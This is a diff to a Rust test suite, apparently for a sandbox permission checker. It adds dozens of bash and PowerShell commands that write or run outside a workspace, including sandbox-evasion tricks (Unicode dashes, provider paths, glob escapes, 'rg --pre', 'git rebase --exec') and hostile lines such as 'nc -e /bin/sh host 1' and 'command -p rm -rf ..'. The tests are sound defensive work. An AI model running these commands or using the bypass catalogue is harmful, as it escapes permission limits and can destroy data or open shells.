@@ -409,6 +409,87 @@ fn shell_writes_outside_the_workspace_are_outside_in_both_readers() {
         ("powershell", "New-Item -Path HKCU:\\Software\\Permsec"),
         ("powershell", "echo x > ../ps-redirect.txt"),
         ("powershell", "Get-Content README.md | Out-File ../out.txt"),
+        // rev2's review of 261a5c95 (F1-F11, each confirmed in a real shell) and the
+        // closed-set audit that followed it (`tests/test_permsec_shell_writes.py` holds the same)
+        ("powershell", "Set-Content -- ../x y"),
+        ("powershell", "Set-Content -Value y -- ../x"),
+        ("powershell", "Set-Content \u{2013}Path ../x y"),
+        ("powershell", "Set-Content \u{2014}Path ../x y"),
+        ("powershell", "Set-Content \u{2015}Path ../x y"),
+        ("powershell", "Out-File \u{2013}FilePath ../x"),
+        ("powershell", "Set-Location \u{2013}Path ..; ni x"),
+        ("powershell", "Set-Content -Path \u{2018}../x\u{2019} y"),
+        ("powershell", "Set-Content -Path \u{201c}../x\u{201d} y"),
+        (
+            "powershell",
+            "Set-Content Microsoft.PowerShell.Core\\FileSystem::..\\x y",
+        ),
+        ("powershell", "Set-Content Core\\FileSystem::..\\x y"),
+        (
+            "powershell",
+            "Copy-Item README.md -Destination filesystem::..\\x",
+        ),
+        ("powershell", "Set-Content -Path ./README.md, ../x -Value y"),
+        ("powershell", "Set-Content README.md, ../x y"),
+        ("powershell", "Set-Content README.md,../x y"),
+        ("powershell", "Set-Content -Path ./README.md ,../x -Value y"),
+        ("powershell", "Set-Content -Path ./README.md , ../x -Value y"),
+        ("bash", "sh -c 'cp README.md .?/target.txt'"),
+        ("bash", "sh -c 'echo x > .?/t'"),
+        ("bash", "cp README.md .?/target.txt"),
+        ("bash", "cp README.md .*/x"),
+        ("bash", "cp README.md [.][.]/x"),
+        ("bash", "echo x > .?"),
+        ("powershell", "Set-Content -Path .?/x y"),
+        ("bash", "command cd .. && touch x"),
+        ("bash", "command cd ..; touch x"),
+        ("bash", "command -p cd .. && touch x"),
+        ("bash", "builtin cd ..; touch x"),
+        ("powershell", "$x = Set-Location ..; New-Item y"),
+        ("powershell", "<# x #> Set-Content ../x y"),
+        ("powershell", "<#x#>Set-Content ../x y"),
+        ("powershell", "Get-ChildItem; <# x #> Set-Content ../x y"),
+        ("bash", "rg --pre 'touch ../x' foo"),
+        ("bash", "rg --pre=sh foo"),
+        ("bash", "rg --hostname-bin ./evil foo"),
+        ("bash", "fd -x touch ../x"),
+        ("bash", "fd -X rm"),
+        ("bash", "fd --exec-batch rm"),
+        ("bash", "git grep -O'touch ../x' foo"),
+        ("bash", "git grep --open-files-in-pager=vi foo"),
+        ("bash", "less -o ../x README.md"),
+        ("bash", "less -o../x README.md"),
+        ("bash", "less --log-file=../x README.md"),
+        ("bash", "LESS=-o../x less README.md"),
+        ("bash", "LESS='-o../x' git log"),
+        ("bash", "tree -R -H . -L 1 .."),
+        ("bash", "sort --compress-program=./evil README.md"),
+        ("bash", "sort -T .. README.md"),
+        ("bash", "date -s 2020-01-01"),
+        ("bash", "hostname evil"),
+        ("bash", "file -C -m magic"),
+        ("bash", "yq -s '.a' x.yaml"),
+        ("bash", "ag --pager 'touch ../x' foo"),
+        ("bash", "printf -v PATH %s . ; ls"),
+        ("bash", "command -p touch ../x"),
+        ("bash", "command -p rm -rf .."),
+        ("bash", "git rebase --exec 'touch ../x' HEAD~1"),
+        ("bash", "git rebase -x 'touch ../x' HEAD~1"),
+        ("bash", "git rebase --exec=touch HEAD~1"),
+        ("bash", "git bisect run touch ../x"),
+        ("bash", "git maintenance start"),
+        ("powershell", "Get-ChildItem .. | Move-Item -Destination ."),
+        (
+            "powershell",
+            "New-Item -ItemType HardLink -Path l -Value ../x",
+        ),
+        (
+            "powershell",
+            "New-Item -ItemType SymbolicLink -Path l -Value ../x",
+        ),
+        ("powershell", "ni -Type Junction l -Value .."),
+        ("powershell", "mv README.md -Dest:.."),
+        ("bash", "patch -p1 -i fix.diff"),
     ]
     .into_iter()
     .map(|(shell, command)| (shell, command.replace("{other}", &other_text)))
@@ -445,6 +526,24 @@ fn shell_writes_outside_the_workspace_are_outside_in_both_readers() {
         ),
         ("powershell", "Copy-Item README.md src/c.md"),
         ("powershell", "echo x > notes.txt"),
+        ("bash", "rg foo src"),
+        ("bash", "fd -e py"),
+        ("bash", "less README.md"),
+        ("bash", "git grep foo"),
+        ("bash", "git rebase main"),
+        ("bash", "touch src/*.py"),
+        ("bash", "command -v git"),
+        ("bash", "printf '%s' x > notes.txt"),
+        ("bash", "sort README.md"),
+        ("bash", "tree -L 2 src"),
+        (
+            "powershell",
+            "New-Item -ItemType File -Path n.txt -Value '../x'",
+        ),
+        (
+            "powershell",
+            "Set-Content -Path notes.txt -Value x -Encoding utf8",
+        ),
     ]
     .into_iter()
     .map(|(shell, command)| (shell, command.replace("{ws}", &ws_native)))
@@ -476,6 +575,21 @@ fn shell_writes_outside_the_workspace_are_outside_in_both_readers() {
             "Invoke-WebRequest https://example.com -OutFile ../page.html",
         ),
         ("powershell", "Remove-Item -Recurse ../gone"),
+        ("bash", "git archive -o ../x.zip HEAD"),
+        ("bash", "git fetch --upload-pack='touch ../x' origin"),
+        ("bash", "git push --receive-pack='touch ../x' origin"),
+        ("bash", "git submodule foreach 'touch ../x'"),
+        ("bash", "ssh -o ProxyCommand='touch ../x' host"),
+        ("bash", "ssh -F ./cfg host"),
+        ("bash", "rsync -e 'touch ../x' a host:b"),
+        ("bash", "scp -S ./evil a host:b"),
+        ("bash", "curl -w '%output{../x}' https://example.com"),
+        ("bash", "wget --config=./rc https://example.com"),
+        ("bash", "gh config set editor vim"),
+        ("bash", "gh auth setup-git"),
+        ("bash", "gh alias set x '!touch ../x' --shell"),
+        ("bash", "nc -e /bin/sh host 1"),
+        ("bash", "ncat --sh-exec 'touch ../x' host 1"),
     ]
     .into_iter()
     .map(|(shell, command)| (shell, command.replace("{other}", &other_text)))
@@ -510,6 +624,14 @@ fn shell_writes_outside_the_workspace_are_outside_in_both_readers() {
                     "{shell}: {command}\n    expected within={expect_within}; python within={python_within} {} {}; rust within={} {} {:?} {:?}",
                     python["category"], python["outside"], native.within, native.category,
                     native.outside, native.resources
+                ));
+            }
+            // A read is granted in every mode, whatever `within` says: nothing that writes or
+            // runs outside may be read as one, in either reader.
+            if !expect_within && (native.category == "read" || python["category"] == "read") {
+                failures.push(format!(
+                    "{shell}: {command}\n    read as a read (granted in every mode): python {} rust {}",
+                    python["category"], native.category
                 ));
             }
             if expect_within && python["category"].as_str() != Some(native.category.as_str()) {
